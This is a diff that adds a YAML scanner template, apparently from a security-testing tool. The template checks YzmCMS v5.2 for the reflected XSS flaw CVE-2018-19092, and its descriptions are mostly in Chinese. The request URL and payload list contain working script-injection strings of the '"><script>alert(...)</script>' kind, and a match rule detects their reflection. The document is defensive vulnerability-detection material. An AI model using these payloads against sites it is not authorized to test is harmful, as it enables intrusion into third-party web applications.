@@ -1,0 +1,74 @@
+Id:
+VulnIde: 'vuln-Tss-20950'
+Name: '(CVE-2018-19092) YzmCMS v5.2 xss漏洞（同结构参数变体合并 x3）'
+CVEId: 'CVE-2018-19092'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/search/index/archives/pubtime/1526387722/page/1.htmltqh3l%22%3e%3cscript%3ealert(1)%3c%2fscript%3er6qt2=1?q=$payload'
+    Headers: |-
+      Cookie: PHPSESSID=u0bh5qnr84qsu9aa0oj8vpkuk
+    Payloads:
+      - '"><script>alert(tss190923)</script>'
+      - '"><script>alert(tss190924)</script>'
+      - '"><script>alert(tss819092)</script>'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（3 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      tss190923
+      tss190924
+      tss819092
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.1'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 3 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /search/index/archives/pubtime/1526387722/page/1.htmltqh3l%22%3e%3cscript%3ealert(1)%3c%2fscript%3er6qt2=1，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-cve-2018-19092-3.yaml | (CVE-2018-19092) YzmCMS v5.2 xss漏洞
+  - vuln-cve-2018-19092-4.yaml | (CVE-2018-19092) YzmCMS v5.2 xss漏洞
+  - vuln-cve-2018-19092.yaml | (CVE-2018-19092) YzmCMS v5.2 xss漏洞
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  https://nvd.nist.gov/vuln/detail/CVE-2018-19092 http://192.168.1.40/search/index/archives/pubtime/1526387722.html
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: (CVE-2018-19092) YzmCMS v5.2 xss漏洞（同结构参数变体合并 x3）
+    Description: |
+      【合并说明】本模板由 3 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /search/index/archives/pubtime/1526387722/page/1.htmltqh3l%22%3e%3cscript%3ealert(1)%3c%2fscript%3er6qt2=1，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-cve-2018-19092-3.yaml | (CVE-2018-19092) YzmCMS v5.2 xss漏洞
+      - vuln-cve-2018-19092-4.yaml | (CVE-2018-19092) YzmCMS v5.2 xss漏洞
+      - vuln-cve-2018-19092.yaml | (CVE-2018-19092) YzmCMS v5.2 xss漏洞
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: Merged parameter-variant template (x3)
+    Description: |
+      Merged from 3 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
